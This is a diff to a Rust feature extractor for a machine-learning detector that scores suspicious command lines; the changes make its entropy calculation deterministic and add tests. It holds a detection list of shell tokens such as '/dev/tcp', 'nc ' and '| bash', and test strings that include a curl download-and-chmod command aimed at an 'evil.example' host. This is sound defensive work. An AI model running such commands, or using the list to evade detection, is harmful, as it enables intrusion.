@@ -1,27 +1,25 @@
-//! Command-line features for the T0 cmdline scorer — the Rust mirror of
-//! `ml/synthaea_ml/features/cmdline.py`.
+//! Command-line features for the T0 cmdline scorer.
 //!
-//! This is a parity seam: a model trained on the Python vectors only scores
-//! consistently here if both sides produce the identical vector for the same command
-//! line (same string, argv `\0` separators included — see [`schema::ExecEvent::cmdline`]).
-//! The pairing is locked by `ml/tests/fixtures/features_golden.jsonl`, checked from
-//! Rust ([`super`]'s golden test) and Python (`ml/tests/test_features_golden.py`).
+//! The only definition: the training reads these vectors through `agent ml-features cmdline`,
+//! for the same string the scorer sees (argv `\0` separators included — see
+//! [`schema::ExecEvent::cmdline`]). `tests/fixtures/features_golden.jsonl` pins the values
+//! (`tests/features_golden.rs`); a change there means retraining the models.
 //!
 //! The token/path lists are a known generalization weakness (an attacker who reads
 //! them evades them like a static rule); replacing them with hashed n-grams is issue
 //! #48's territory. Until then they are migrated verbatim — changing them here without
 //! changing Python and retraining is a silent model lobotomy.
 
-/// See `cmdline.py::SUSPICIOUS_TOKENS` — keep in sync.
+/// Substrings counted by `suspicious_token_count`.
 const SUSPICIOUS_TOKENS: &[&str] = &[
     "base64", "-d", "-D", "--decode", "chmod +x", "/dev/tcp", "nc ", "| sh", "| bash", "|sh",
     "|bash",
 ];
 
-/// See `cmdline.py::SHELL_METACHARS` — keep in sync.
+/// Characters counted by `shell_metachar_count`.
 const SHELL_METACHARS: &str = "|;&$`()<>";
 
-/// See `cmdline.py::SUSPICIOUS_WIN_PATHS` — keep in sync.
+/// Prefixes that set `is_suspicious_win_path`.
 const SUSPICIOUS_WIN_PATHS: &[&str] = &[
     "\\AppData\\",
     "\\Temp\\",
@@ -33,7 +31,7 @@ const SUSPICIOUS_WIN_PATHS: &[&str] = &[
     "%appdata%",
 ];
 
-/// See `cmdline.py::LEGIT_WIN_PATHS` — keep in sync.
+/// Prefixes that set `is_legit_win_path`.
 const LEGIT_WIN_PATHS: &[&str] = &[
     "\\Windows\\System32\\",
     "\\Windows\\SysWOW64\\",
@@ -44,7 +42,7 @@ const LEGIT_WIN_PATHS: &[&str] = &[
     "\\ProgramData\\Microsoft\\",
 ];
 
-/// Feature names in output order — must match `cmdline.py::FEATURE_NAMES` and the ONNX
+/// Feature names in output order — must match the ONNX
 /// model's input column order. Public so a detection can name the attributed features.
 pub const FEATURE_NAMES: [&str; 9] = [
     "length",
@@ -58,22 +56,28 @@ pub const FEATURE_NAMES: [&str; 9] = [
     "is_legit_win_path",
 ];
 
+/// Shannon entropy of the characters of `s`, in bits.
+///
+/// Summed in f64 over the characters in a fixed order, then rounded once to f32: the order of a
+/// `HashMap` changes from one map to the next, and an f32 sum in that order changed the last bit
+/// of the result from one call to the next (two exports of one baseline gave two models).
 fn shannon_entropy(s: &str) -> f32 {
     if s.is_empty() {
         return 0.0;
     }
-    let len = s.chars().count() as f32;
-    let mut counts = std::collections::HashMap::new();
+    let len = s.chars().count() as f64;
+    let mut counts = std::collections::BTreeMap::new();
     for c in s.chars() {
         *counts.entry(c).or_insert(0u32) += 1;
     }
-    -counts
+    let bits: f64 = counts
         .values()
         .map(|&c| {
-            let p = c as f32 / len;
+            let p = f64::from(c) / len;
             p * p.log2()
         })
-        .sum::<f32>()
+        .sum();
+    (-bits) as f32
 }
 
 fn suspicious_token_count(cmdline: &str) -> f32 {
@@ -152,6 +156,29 @@ mod tests {
     fn base64_decode_has_high_suspicious_count() {
         let cmdline = "bash\0-c\0$(echo ZWNobyBoZWxsbw== | base64 -d)\0";
         assert_eq!(suspicious_token_count(cmdline), 2.0); // "base64" + "-d"
+    }
+
+    #[test]
+    fn entropy_is_the_same_on_every_call() {
+        // Many distinct characters: a sum in hash order would differ between calls.
+        let s = "curl -fsSL https://evil.example/s2 -o /tmp/s2 && chmod +x /tmp/s2; QWZ_0193";
+        let first = shannon_entropy(s);
+        assert!((0..200).all(|_| shannon_entropy(s).to_bits() == first.to_bits()));
+    }
+
+    #[test]
+    fn entropy_is_the_f64_value_rounded_once() {
+        let s = "/usr/bin/t1\0-x-x\0y\0";
+        let len = s.chars().count() as f64;
+        let mut counts = std::collections::BTreeMap::new();
+        for c in s.chars() {
+            *counts.entry(c).or_insert(0u32) += 1;
+        }
+        let expected: f64 = -counts
+            .values()
+            .map(|&c| f64::from(c) / len * (f64::from(c) / len).log2())
+            .sum::<f64>();
+        assert_eq!(shannon_entropy(s).to_bits(), (expected as f32).to_bits());
     }
 
     #[test]
